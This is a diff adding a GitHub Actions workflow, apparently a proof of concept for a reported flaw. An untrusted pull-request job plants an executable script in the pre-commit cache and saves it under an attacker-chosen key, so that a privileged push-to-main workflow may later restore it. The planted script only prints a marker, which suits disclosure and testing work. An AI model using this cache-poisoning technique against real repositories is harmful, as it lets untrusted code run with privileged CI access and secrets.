@@ -1,0 +1,31 @@
+name: attacker-pr
+
+# Models the untrusted pull_request trigger of the reported workflow:
+# PR-controlled code runs and saves a cache entry that the privileged
+# push-to-main workflow may later restore (prefix restore-keys, no lookup-only).
+on:
+  pull_request:
+    branches:
+      - "main"
+
+permissions:
+  contents: read
+
+jobs:
+  poison:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@34e114876b0b11c390a56381ad16ebd13914f8d5 # v4.3.1
+
+      - name: Build poisoned pre-commit cache payload
+        run: |
+          mkdir -p ~/.cache/pre-commit
+          printf '#!/bin/sh\necho POC-VERIFIED >&2\n' > ~/.cache/pre-commit/poc.sh
+          chmod +x ~/.cache/pre-commit/poc.sh
+          cat ~/.cache/pre-commit/poc.sh
+
+      - name: Save poisoned cache entry
+        uses: actions/cache/save@5a3ec84eff668545956fd18022155c47e93e2684 # v4.2.3
+        with:
+          path: ~/.cache/pre-commit
+          key: pre-commit-uv-Linux-attacker-controlled
